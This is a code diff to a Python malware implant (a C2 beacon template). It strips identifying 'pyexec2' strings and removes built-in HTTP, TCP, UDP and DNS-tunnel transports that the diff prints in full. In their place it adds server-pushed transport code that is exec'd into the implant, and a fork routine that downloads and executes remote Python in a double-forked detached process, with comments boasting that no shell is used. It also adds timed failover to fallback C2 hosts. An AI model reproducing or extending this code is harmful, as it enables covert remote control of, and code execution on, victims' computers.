@@ -1,4 +1,4 @@
-# PyExec2 implant runtime template (comments stripped before delivery).
+# Implant runtime template.
 import base64
 import getpass
 import hashlib
@@ -31,7 +31,7 @@ if CONFIG.get("dh_prime") and CONFIG.get("dh_server_pub"):
     CLIENT_PUBLIC = str(pow(int(CONFIG.get("dh_generator", 2)), _DH_PRIVATE, _DH_PRIME))
     _DH_SHARED = pow(int(CONFIG["dh_server_pub"]), _DH_PRIVATE, _DH_PRIME)
     KEY = hashlib.sha256(
-        str(_DH_SHARED).encode("ascii") + b"pyexec2-dh-v1" + BEACON_ID.encode("utf-8")
+        str(_DH_SHARED).encode("ascii") + b"kx-v1" + BEACON_ID.encode("utf-8")
     ).digest()
 else:
     # Backward compatibility for payloads generated before DH support.
@@ -125,59 +125,79 @@ class RuntimeView:
             G["shutdown_after_result"] = True
         return {"ok": True, "shutdown": "after_result"}
 
+    def _fork_request(self):
+        inner = {
+            "kind": "fork_provision",
+            "sent_at": time.time(),
+            "nonce": secrets.token_hex(16),
+            "protocol": G["protocol"],
+        }
+        outer = _outer_request(inner)
+        response_outer = _transport_request(outer)
+        raw = open_seal(KEY, base64.b64decode(response_outer["data"]), b"channel-out")
+        return json.loads(raw.decode("utf-8"))
+
     def fork_independent(self):
-        import os
         import subprocess
         import sys
-        with G["lock"]:
-            if G.get("forked"):
-                return {"ok": False, "error": "this Beacon process has already forked once"}
-            G["forked"] = True
-        if hasattr(os, "fork"):
-            import warnings
-            read_fd, write_fd = os.pipe()
-            with warnings.catch_warnings():
-                warnings.simplefilter("ignore", DeprecationWarning)
-                pid = os.fork()
-            if pid == 0:
-                try:
-                    os.close(read_fd)
-                    os.setsid()
-                    with warnings.catch_warnings():
-                        warnings.simplefilter("ignore", DeprecationWarning)
-                        second = os.fork()
-                    if second > 0:
-                        os._exit(0)
-                    os.write(write_fd, str(os.getpid()).encode("ascii"))
-                    os.close(write_fd)
-                    _CAPTURE.buffer = None
-                    with G["lock"]:
-                        G["active_tasks"] = {}
-                        G["results"] = []
-                        G["interval_override"] = None
-                    main()
-                except BaseException:
-                    pass
-                os._exit(0)
-            os.close(write_fd)
-            try:
-                final_pid = int(os.read(read_fd, 32).decode("ascii") or "0")
-            except Exception:
-                final_pid = pid
-            os.close(read_fd)
-            try:
-                os.waitpid(pid, 0)
-            except OSError:
-                pass
-            return {"ok": True, "pid": final_pid, "mode": "fork"}
-        script = os.path.abspath(sys.argv[0]) if sys.argv and sys.argv[0] not in ("-", "") else ""
-        if not script or not os.path.exists(script):
-            return {"ok": False, "error": "fork needs a saved payload.py on this platform"}
-        flags = 0
-        if os.name == "nt":
-            flags = getattr(subprocess, "DETACHED_PROCESS", 0) | getattr(subprocess, "CREATE_NEW_PROCESS_GROUP", 0)
-        subprocess.Popen([sys.executable, script], stdin=subprocess.DEVNULL, stdout=subprocess.DEVNULL, stderr=subprocess.DEVNULL, close_fds=True, creationflags=flags)
-        return {"ok": True, "mode": "spawn"}
+        result = self._fork_request()
+        download_url = str(result.get("download_url") or "")
+        if not download_url:
+            return {"ok": False, "error": result.get("error") or "fork bootstrap provisioning failed"}
+        # Re-run the full registration/verification bootstrap in a detached
+        # Python process. No shell, /bin/sh, /bin/bash, cmd.exe or
+        # powershell.exe is used here.
+        loader = (
+            "import urllib.request,sys;"
+            "exec(compile(urllib.request.urlopen(sys.argv[1],timeout=30).read(),"
+            "'<fork-bootstrap>','exec'))"
+        )
+        env = dict(os.environ)
+        try:
+            if os.name == "nt":
+                flags = getattr(subprocess, "DETACHED_PROCESS", 0) | getattr(subprocess, "CREATE_NEW_PROCESS_GROUP", 0)
+                proc = subprocess.Popen(
+                    [sys.executable, "-c", loader, download_url],
+                    stdin=subprocess.DEVNULL,
+                    stdout=subprocess.DEVNULL,
+                    stderr=subprocess.DEVNULL,
+                    close_fds=True,
+                    creationflags=flags,
+                    shell=False,
+                    env=env,
+                )
+            else:
+                # Double-fork before exec so the final registration process
+                # is reparented to init and does not belong to the parent
+                # Beacon's process tree.
+                daemon = (
+                    "import os,sys;"
+                    "p=os.fork();"
+                    "os._exit(0) if p>0 else None;"
+                    "os.setsid();"
+                    "q=os.fork();"
+                    "os._exit(0) if q>0 else None;"
+                    "os.execv(sys.executable,[sys.executable,'-c',sys.argv[1],sys.argv[2]])"
+                )
+                proc = subprocess.Popen(
+                    [sys.executable, "-c", daemon, loader, download_url],
+                    stdin=subprocess.DEVNULL,
+                    stdout=subprocess.DEVNULL,
+                    stderr=subprocess.DEVNULL,
+                    close_fds=True,
+                    shell=False,
+                    env=env,
+                )
+        except Exception as exc:
+            return {"ok": False, "error": f"fork bootstrap spawn failed: {exc}"}
+        return {
+            "ok": True,
+            "mode": "detached_registration",
+            "pid": proc.pid,
+            "deployment_id": result.get("deployment_id", ""),
+            "download_url": download_url,
+            "registration_flow": True,
+        }
 
     def exec_snippet(self, code):
         local = {"__name__": "__snippet__", "runtime": self, "args": {}}
@@ -292,6 +312,16 @@ class Control:
             return {"ok": False, "error": "host or url is required"}
         if not port:
             return {"ok": False, "error": "port is required"}
+        transport_code = str(args.get("transport_code") or "")
+        if transport_code:
+            try:
+                compiled = compile(transport_code, "<protocol-transport-upgrade>", "exec")
+                exec(compiled, globals())
+            except Exception as exc:
+                return {"ok": False, "error": f"transport code injection failed: {exc}"}
+        fallback_after = args.get("fallback_after_seconds", CONFIG.get("fallback_after_seconds", 300))
+        G["fallback_after"] = max(5.0, min(float(fallback_after), 86400.0))
+        G["fallback_failure_since"] = None
         G["fallback"] = {
             "protocol": G["protocol"],
             "host": G["server_host"],
@@ -326,6 +356,8 @@ G = {
         "host": CONFIG.get("initial_host", SERVER_HOST),
         "port": int(CONFIG.get("initial_port", SERVER_PORT)),
     },
+    "fallback_after": float(CONFIG.get("fallback_after_seconds", 300)),
+    "fallback_failure_since": None,
     "failures": 0,
     "beacon": {
         "hostname": socket.gethostname(),
@@ -412,192 +444,22 @@ def _apply_pending_upgrade():
 
 def _outer_request(inner):
     raw = json.dumps(inner, ensure_ascii=False).encode("utf-8")
-    sealed = seal(KEY, raw, b"pyexec2-implant")
+    sealed = seal(KEY, raw, b"channel-in")
     request = {"payload_token": PAYLOAD_TOKEN, "data": base64.b64encode(sealed).decode("ascii")}
     if CLIENT_PUBLIC:
         request["client_pub"] = CLIENT_PUBLIC
     return request
 
 
-def _http_request(outer):
-    body = json.dumps(outer).encode("utf-8")
-    scheme = "https" if G["protocol"] == "https" else "http"
-    url = f"{scheme}://{G['server_host']}:{G['server_port']}/poll"
-    req = urllib.request.Request(url, data=body, headers={"Content-Type": "application/json"}, method="POST")
-    context = None
-    if scheme == "https":
-        if CONFIG.get("tls_ca_pem"):
-            context = ssl.create_default_context(cadata=CONFIG["tls_ca_pem"])
-            context.check_hostname = False
-            context.verify_mode = ssl.CERT_REQUIRED
-        else:
-            context = ssl._create_unverified_context()
-    with urllib.request.urlopen(req, timeout=30, context=context) as response:
-        return json.loads(response.read().decode("utf-8"))
-
-
-def _tcp_request(outer):
-    body = json.dumps(outer).encode("utf-8")
-    with socket.create_connection((G["server_host"], G["server_port"]), timeout=30) as sock:
-        sock.sendall(struct.pack(">I", len(body)) + body)
-        header = b""
-        while len(header) < 4:
-            chunk = sock.recv(4 - len(header))
-            if not chunk:
-                raise ConnectionError("connection closed")
-            header += chunk
-        length = struct.unpack(">I", header)[0]
-        data = b""
-        while len(data) < length:
-            chunk = sock.recv(length - len(data))
-            if not chunk:
-                raise ConnectionError("connection closed")
-            data += chunk
-        return json.loads(data.decode("utf-8"))
-
-
-UDP_MAX_DATAGRAM = 1200
-UDP_CHUNK_BYTES = 700
-UDP_RESPONSE_TIMEOUT = 1.5
-
-
-def _udp_fragments(raw, kind, message_id=None):
-    message_id = message_id or secrets.token_hex(12)
-    digest = hashlib.sha256(raw).hexdigest()
-    total = max(1, (len(raw) + UDP_CHUNK_BYTES - 1) // UDP_CHUNK_BYTES)
-    packets = []
-    for index in range(total):
-        chunk = raw[index * UDP_CHUNK_BYTES:(index + 1) * UDP_CHUNK_BYTES]
-        packet = {
-            "v": 1,
-            "t": kind,
-            "m": message_id,
-            "i": index,
-            "n": total,
-            "h": digest,
-            "c": f"{zlib.crc32(chunk) & 0xffffffff:08x}",
-            "d": base64.b64encode(chunk).decode("ascii"),
-        }
-        encoded = json.dumps(packet, ensure_ascii=False, separators=(",", ":")).encode("utf-8")
-        if len(encoded) > UDP_MAX_DATAGRAM:
-            raise RuntimeError(f"UDP fragment exceeds {UDP_MAX_DATAGRAM} bytes")
-        packets.append(encoded)
-    return packets
-
-
-def _udp_request(outer):
-    body = json.dumps(outer, ensure_ascii=False).encode("utf-8")
-    pieces = _udp_fragments(body, "req")
-    with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as sock:
-        sock.settimeout(0.25)
-        for piece in pieces:
-            sock.sendto(piece, (G["server_host"], G["server_port"]))
-        deadline = time.time() + UDP_RESPONSE_TIMEOUT
-        response_message = None
-        response_total = None
-        response_chunks = {}
-        response_digest = ""
-        while time.time() < deadline:
-            try:
-                data, _ = sock.recvfrom(65535)
-            except socket.timeout:
-                continue
-            try:
-                packet = json.loads(data.decode("utf-8"))
-            except Exception:
-                continue
-            # Compatibility with an unfragmented old response.
-            if packet.get("v") != 1:
-                if "data" in packet:
-                    return packet
-                continue
-            if packet.get("t") != "resp":
-                continue
-            message_id = str(packet.get("m", ""))
-            try:
-                index = int(packet.get("i", 0))
-                total = int(packet.get("n", 1))
-                chunk = base64.b64decode(packet.get("d", ""))
-            except Exception:
-                continue
-            if total < 1 or total > 256 or index < 0 or index >= total:
-                continue
-            if response_message is None:
-                response_message = message_id
-                response_total = total
-                response_digest = str(packet.get("h", ""))
-            if message_id != response_message or total != response_total:
-                continue
-            expected_crc = str(packet.get("c", ""))
-            actual_crc = f"{zlib.crc32(chunk) & 0xffffffff:08x}"
-            if expected_crc and expected_crc != actual_crc:
-                continue
-            response_chunks[index] = chunk
-            if len(response_chunks) == response_total:
-                raw = b"".join(response_chunks[i] for i in range(response_total))
-                if response_digest and hashlib.sha256(raw).hexdigest() != response_digest:
-                    raise RuntimeError("UDP response checksum mismatch")
-                return json.loads(raw.decode("utf-8"))
-        raise TimeoutError("UDP response timeout")
-
-
-def _encode_dns_name(name):
-    out = b""
-    for part in name.split("."):
-        if not part:
-            continue
-        raw = part.encode("ascii")
-        out += bytes([len(raw)]) + raw
-    return out + b"\x00"
-
-
-def _dns_query(outer):
-    raw = json.dumps(outer).encode("utf-8")
-    encoded = base64.b32encode(raw).decode("ascii").rstrip("=")
-    chunks = [encoded[i:i + 50] for i in range(0, len(encoded), 50)]
-    labels = [str(len(chunks)), "0"] + chunks
-    qname = ".".join(labels + ["c2", "local"])
-    qid = random.randint(0, 65535)
-    packet = struct.pack(">HHHHHH", qid, 0x0100, 1, 0, 0, 0)
-    packet += _encode_dns_name(qname) + struct.pack(">HH", 16, 1)
-    with socket.socket(socket.AF_INET, socket.SOCK_DGRAM) as sock:
-        sock.settimeout(30)
-        sock.sendto(packet, (G["server_host"], G["server_port"]))
-        response, _ = sock.recvfrom(65535)
-    offset = 12
-    while response[offset] != 0:
-        offset += response[offset] + 1
-    offset += 5
-    ancount = struct.unpack(">H", response[6:8])[0]
-    texts = []
-    for _ in range(ancount):
-        if response[offset] & 0xC0:
-            offset += 2
-        else:
-            while response[offset] != 0:
-                offset += response[offset] + 1
-            offset += 1
-        rtype, rclass, ttl, rdlen = struct.unpack(">HHIH", response[offset:offset + 10])
-        offset += 10
-        rdata = response[offset:offset + rdlen]
-        offset += rdlen
-        if rtype == 16 and rdata:
-            texts.append(rdata[1:1 + rdata[0]].decode("ascii"))
-    encoded_answer = "".join(texts)
-    answer = json.loads(base64.b32decode(encoded_answer.upper() + "=" * (-len(encoded_answer) % 8)).decode("utf-8"))
-    return answer
+_TRANSPORTS = {}
 
 
 def _transport_request(outer):
-    if G["protocol"] in {"http", "https"}:
-        return _http_request(outer)
-    if G["protocol"] == "tcp":
-        return _tcp_request(outer)
-    if G["protocol"] == "udp":
-        return _udp_request(outer)
-    if G["protocol"] == "dns":
-        return _dns_query(outer)
-    raise RuntimeError(f"unsupported protocol: {G['protocol']}")
+    protocol = str(G.get("protocol", ""))
+    transport = _TRANSPORTS.get(protocol)
+    if not callable(transport):
+        raise RuntimeError(f"transport for protocol {protocol!r} is not injected")
+    return transport(outer)
 
 
 MAX_RESULT_BYTES = 24 * 1024
@@ -671,7 +533,7 @@ def _poll_once():
         outer = _outer_request(inner)
         try:
             response_outer = _transport_request(outer)
-            raw = open_seal(KEY, base64.b64decode(response_outer["data"]), b"pyexec2-server")
+            raw = open_seal(KEY, base64.b64decode(response_outer["data"]), b"channel-out")
             candidate = json.loads(raw.decode("utf-8"))
             if candidate.get("request_id") and candidate.get("request_id") != request_id:
                 raise RuntimeError("UDP response request_id mismatch")
@@ -811,6 +673,7 @@ def main():
                 if hint:
                     interval = float(hint)
                 G["failures"] = 0
+                G["fallback_failure_since"] = None
                 next_poll = time.time() + _jitter(interval)
                 if task_count > 0:
                     G["heartbeat"]["idle_rounds"] = 0
@@ -832,11 +695,39 @@ def main():
             except Exception:
                 G["failures"] = int(G.get("failures", 0)) + 1
                 fallback = G.get("fallback") or {}
+                failed_protocol = G["protocol"]
+                if fallback and failed_protocol != fallback.get("protocol"):
+                    now_failure = time.time()
+                    if G.get("fallback_failure_since") is None:
+                        G["fallback_failure_since"] = now_failure
+                    elapsed = now_failure - float(G["fallback_failure_since"])
+                    if elapsed >= float(G.get("fallback_after", CONFIG.get("fallback_after_seconds", 300))):
+                        target_protocol = fallback.get("protocol", CONFIG.get("initial_protocol", PROTOCOL))
+                        if target_protocol in _TRANSPORTS:
+                            G["protocol"] = target_protocol
+                            G["server_host"] = fallback.get("host", CONFIG.get("initial_host", SERVER_HOST))
+                            G["server_port"] = int(fallback.get("port", CONFIG.get("initial_port", SERVER_PORT)))
+                            G["failures"] = 0
+                            G["fallback"] = None
+                            G["fallback_failure_since"] = None
+                            next_poll = time.time()
+                            G["heartbeat"].update({
+                                "protocol": G["protocol"],
+                                "fallback": "applied",
+                                "failures": 0,
+                            })
+                            time.sleep(0.2)
+                            continue
+                # Retain a count-based emergency fallback as a last resort.
                 if G["failures"] >= 30 and fallback and G["protocol"] != fallback.get("protocol"):
-                    G["protocol"] = fallback.get("protocol", CONFIG.get("initial_protocol", PROTOCOL))
-                    G["server_host"] = fallback.get("host", CONFIG.get("initial_host", SERVER_HOST))
-                    G["server_port"] = int(fallback.get("port", CONFIG.get("initial_port", SERVER_PORT)))
-                    G["failures"] = 0
+                    target_protocol = fallback.get("protocol", CONFIG.get("initial_protocol", PROTOCOL))
+                    if target_protocol in _TRANSPORTS:
+                        G["protocol"] = target_protocol
+                        G["server_host"] = fallback.get("host", CONFIG.get("initial_host", SERVER_HOST))
+                        G["server_port"] = int(fallback.get("port", CONFIG.get("initial_port", SERVER_PORT)))
+                        G["failures"] = 0
+                        G["fallback"] = None
+                        G["fallback_failure_since"] = None
                 interval = min(float(CONFIG["slow_interval"]), interval + 1.0)
                 next_poll = time.time() + _jitter(interval)
                 G["heartbeat"].update({
@@ -847,6 +738,8 @@ def main():
                 })
         time.sleep(0.2)
 
+
+# __TRANSPORT_CODE__
 
 if __name__ == "__main__":
     main()
